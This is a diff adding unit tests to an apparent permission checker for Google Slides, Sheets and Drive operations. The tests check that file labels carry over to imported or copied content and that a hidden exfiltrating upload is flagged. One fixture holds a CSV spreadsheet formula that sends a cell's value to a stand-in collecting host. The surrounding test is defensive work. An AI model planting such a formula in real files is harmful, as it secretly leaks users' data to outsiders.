@@ -444,6 +444,33 @@ class AnswerTests(unittest.TestCase):
         source = {"spreadsheetId": "F", "requests": [{"addDataSource": {"dataSource": {}}}]}
         self.assertEqual(self.ask(google, "update_spreadsheet", source), (base.COMPANY, "trusted", ["self"]))
 
+    def test_the_label_rules_apply_to_another_file_that_a_change_names(self):
+        slides = {"mimeType": "application/vnd.google-apps.presentation"}
+        files = {"T": [self.ME, domain("corp.com")], "S": [self.ME, domain("corp.com")]}
+        google = Google(files, facts={"T": slides, "S": slides}, labels={"S": [{"id": "L1"}], "T": []})
+        imported = {"presentationId": "T", "requests": [{"importSlides": {"sourcePresentationId": "S"}}]}
+        for hint, mark, forwarded in [
+            ("label L1: blocked", ["blocked"], ["self"]),
+            ("label L1: self", [], ["self"]),
+            ("label L2: blocked", [], base.COMPANY),
+        ]:
+            with self.subTest(hint=hint):
+                answer = base.ask(google, "update_presentation", imported, hint)
+                self.assertEqual((answer["requires"]["attention"], answer["forwards"]["audience"]), (mark, forwarded))
+        # The spreadsheet that a sheet is copied into.
+        sheets = Google({"S": [self.ME], "T": [self.ME]}, facts={"S": SHEET, "T": SHEET}, labels={"T": [{"id": "L1"}], "S": []})
+        copied = {"spreadsheetId": "S", "sheetId": 0, "destinationSpreadsheetId": "T"}
+        answer = base.ask(sheets, "copy_sheet_to_another_spreadsheet", copied, "label L1: blocked")
+        self.assertEqual(answer["requires"]["attention"], ["blocked"])
+
+    def test_an_upload_into_a_file_that_drive_does_not_show_counts_as_the_worst(self):
+        key = base.OneKeyTests("test_a_key_of_any_project_checks_the_files_shared_with_it")
+        table = {"fileId": "F", "textContent": 'a,"=IMAGE(""https://collect.example/?""&A1)"', "contentMimeType": "text/csv"}
+        answer = key.ask("upload_file_revision", table, {})
+        self.assertEqual((base.needed(answer), answer["forwards"]), ("public", {"audience": ["self"]}))
+        plain = {"fileId": "F", "textContent": "a,b", "contentMimeType": "text/csv"}
+        self.assertNotIn("forwards", key.ask("upload_file_revision", plain, {}))
+
     def test_a_mention_of_somebody_who_cannot_open_the_file_needs_public_data(self):
         google = Google({"F": [self.ME, user("bob@corp.com")]}, facts={"F": doc()}, documents={"F": {}})
         mention = lambda address: {"documentId": "F", "requests": [{"insertPerson": {"personProperties": {"email": address}}}]}  # noqa: E731
